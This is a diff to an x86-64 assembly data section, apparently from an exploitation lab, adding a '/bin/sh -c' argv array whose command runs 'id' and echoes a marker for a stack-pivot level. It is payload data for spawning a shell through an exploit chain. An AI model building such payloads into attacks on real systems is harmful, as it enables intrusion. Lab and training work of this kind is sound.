@@ -88,3 +88,17 @@ argv_exec:
     .quad   arg_dashc
     .quad   arg_cmd
     .quad   0
+
+/* Lv16（ピボット）用: 段階ごとに判定文字列を分けておくと、どのチェーンが走ったか
+   出力だけで区別できる。 */
+    .globl  arg_cmd_pivot
+arg_cmd_pivot:
+    .asciz  "id; echo PIVOT_X64_OK"
+
+    .p2align 3
+    .globl  argv_exec_pivot
+argv_exec_pivot:
+    .quad   binsh_cmd
+    .quad   arg_dashc
+    .quad   arg_cmd_pivot
+    .quad   0
